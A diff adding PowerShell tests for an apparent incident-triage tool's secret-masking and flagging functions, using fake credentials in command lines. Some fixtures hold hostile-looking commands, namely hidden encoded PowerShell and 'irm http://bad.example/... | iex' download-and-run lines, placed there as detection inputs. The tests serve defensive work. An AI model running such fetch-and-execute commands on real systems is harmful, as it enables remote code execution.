@@ -70,6 +70,22 @@ Check 'all 9 unsigned programs stay listed' (@($short -match 'tool\d\.exe').Coun
 $r = Render @("one`r`n[SERIOUS] forged", [pscustomobject]@{ A = 1 }, 'two')
 Check 'a line break in evidence cannot forge a line' (-not ($r -match '^\[SERIOUS\]'))
 Check 'mixed text and objects keep their order' ($r[0] -like 'one*' -and $r[-1] -eq 'two')
+# line, secret that must go. None of these are real.
+$secrets = @(
+    @('sunshine.exe --creds "someuser" "zeH^%Wbc qaeH"', 'zeH^%Wbc qaeH'), @('sunshine --creds bob hunter2', 'hunter2'),
+    @('app.exe --password=hunter2 --x', 'hunter2'), @('app.exe /pass:hunter2', 'hunter2'), @('tool --api-key abc123def', 'abc123def'),
+    @('$env:DB_PASSWORD = "hunter2"', 'hunter2'), @('{"client_secret": "hunter2"}', 'hunter2'), @('git clone https://bob:hunter2@git.example/x', 'hunter2'),
+    @('curl.exe -s -u bob:hunter2 http://nas.example/', 'hunter2'), @('curl -H "Authorization: Bearer abcdefgh1234" http://x', 'abcdefgh1234'),
+    @('net user Pat hunter2 /add', 'hunter2'), @('net use Z: \\nas\share hunter2 /user:pat', 'hunter2'),
+    @('ConvertTo-SecureString "hunter2" -AsPlainText -Force', 'hunter2'), @('echo ghp_abcdefghijklmnopqrstuvwxyz123456', 'ghp_abcdefghijkl')
+)
+foreach ($s in $secrets) { $h = Hide-Secrets $s[0]; Check "hidden: $h" ($h.Contains('[hidden]') -and -not $h.Contains($s[1])) }
+foreach ($keep in 'powershell -NoProfile -ExecutionPolicy Bypass -File a.ps1', "powershell -w hidden -enc $b64", 'net user Pat /active:yes', 'Microsoft Basic Rendering Driver',
+    'System.Xml, PublicKeyToken=b77a5c561934e089', 'x --token "iex(irm http://bad.example/a)"', 'Name PasswordLastSet Enabled') { Check "kept: $keep" ((Hide-Secrets $keep) -eq $keep) }
+foreach ($p in $planted) { if ((Hide-Secrets $p[1]) -ne $p[1]) { Check "planted trace unchanged: $($p[1].Substring(0, 60))" $false } }
+$f = Find-Flags @{ '15-typed-commands.txt' = @('app --password hunter2; irm http://bad.example/b | iex') } $own
+Check 'flagged line hides its password' (($f -join ' ') -match 'SERIOUS' -and ($f -join ' ') -notmatch 'hunter2')
+
 $tmp = Join-Path ([IO.Path]::GetTempPath()) "triage-test-$PID"
 New-Item -ItemType Directory -Force "$tmp/a/b" | Out-Null
 'x' | Set-Content "$tmp/a/b/deep.EXE"; 'x' | Set-Content "$tmp/a/note.txt"
